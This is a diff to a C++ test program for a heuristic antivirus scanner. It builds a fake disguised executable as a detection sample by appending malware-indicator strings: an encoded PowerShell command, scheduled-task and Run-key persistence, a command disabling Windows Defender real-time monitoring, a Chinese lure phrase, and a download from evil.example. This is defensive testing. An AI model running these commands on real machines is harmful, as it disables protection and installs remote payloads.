@@ -10,6 +10,7 @@
 #include <iostream>
 #include <string>
 #include <vector>
+#include <windows.h>
 
 namespace {
 
@@ -61,7 +62,15 @@ void ReportBehavior(const std::string& name, const std::string& expected, const 
 } // namespace
 
 int wmain(int argc, wchar_t** argv) {
-    std::wstring base = (argc > 1) ? argv[1] : (av::ExeDir() + L"heuristic_work");
+    std::wstring base;
+    wchar_t tempRoot[MAX_PATH] = {};
+    if (argv[1]) {
+        base = argv[1];
+    } else if (::GetEnvironmentVariableW(L"TEMP", tempRoot, MAX_PATH) > 0) {
+        base = std::wstring(tempRoot) + L"\\StarlingsHeuristicEval";
+    } else {
+        base = av::ExeDir() + L"heuristic_work";
+    }
     std::wstring rulesDir = (argc > 2) ? argv[2] : (av::ExeDir() + L"rules");
     std::error_code ec;
     std::filesystem::create_directories(base, ec);
@@ -130,6 +139,12 @@ int wmain(int argc, wchar_t** argv) {
     std::wstring guardExe = av::ExeDir() + L"StarlingsEndpointSecurityGuard.exe";
     if (std::filesystem::exists(guardExe, ec)) {
         std::filesystem::copy_file(guardExe, fakePe, std::filesystem::copy_options::overwrite_existing, ec);
+        std::ofstream append(fakePe, std::ios::binary | std::ios::app);
+        append << "powershell.exe -encodedcommand SQBFAFgA; schtasks /create /tn up; "
+                  "Set-Mppreference -DisableRealtimeMonitoring $true; currentversion\\run; "
+                  "\xe8\xa1\xa5\xe8\xb4\xb4\xe5\x90\x8d\xe5\x8d\x95 \xe7\xa8\x8e\xe5\x8a\xa1\xef\xbc\x8c"
+                  "URLDownloadToFile http://evil.example/a.exe";
+        append.close();
         Report("malicious disguised PE (double extension + lure)", "malicious", pipeline.ScanFile(fakePe, false));
     } else {
         std::cout << "[SKIP] disguised PE test: guard exe not found at " << av::Utf8FromWide(guardExe) << std::endl;
